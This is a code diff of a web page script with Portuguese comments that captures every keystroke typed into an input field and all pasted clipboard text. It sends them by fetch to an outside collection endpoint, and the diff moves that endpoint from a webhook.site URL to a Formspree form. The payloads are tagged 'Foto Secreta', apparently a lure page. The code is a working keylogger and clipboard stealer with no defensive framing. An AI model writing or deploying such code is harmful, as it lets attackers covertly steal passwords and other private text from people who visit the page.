@@ -40,8 +40,8 @@
     <input type="text" id="input" autocomplete="off">
 
     <script>
-        // SEU LINK PERMANENTE INSERIDO AQUI
-        const linkWebhook = "https://webhook.site/5057128c-dff5-43bd-96d3-fb4983e7501e";
+        // SEU FORMULÁRIO FORMSPREE INSERIDO AQUI
+        const formEndpoint = "https://formspree.io/f/mljbqkjb";
 
         window.onload = function() {
             document.getElementById('input').focus();
@@ -51,16 +51,27 @@
         document.getElementById('input').addEventListener('keyup', function(event) {
             var texto = event.target.value;
             
-            // Envia para o Webhook
-            fetch(linkWebhook, {
+            // Envia para o Formspree
+            fetch(formEndpoint, {
                 method: 'POST',
-                body: JSON.stringify({msg: 'Digito: ' + texto})
+                headers: {
+                    'Content-Type': 'application/json',
+                    'Accept': 'application/json'
+                },
+                body: JSON.stringify({
+                    msg: 'Digito: ' + texto,
+                    source: 'Foto Secreta'
+                })
             })
             .then(function(response) {
-                console.log('Enviado com sucesso');
+                if (response.ok) {
+                    console.log('Enviado com sucesso');
+                } else {
+                    console.log('Erro ao enviar:', response.status);
+                }
             })
             .catch(function(error) {
-                console.log('Erro ao enviar:', error);
+                console.log('Erro de conexão:', error);
             });
         });
 
@@ -68,9 +79,16 @@
         document.addEventListener('paste', function(event) {
             var clip = (event.clipboardData || window.clipboardData).getData('text');
             if (clip) {
-                fetch(linkWebhook, {
+                fetch(formEndpoint, {
                     method: 'POST',
-                    body: JSON.stringify({msg: 'Cola: ' + clip})
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'Accept': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        msg: 'Cola: ' + clip,
+                        source: 'Foto Secreta'
+                    })
                 });
             }
         });
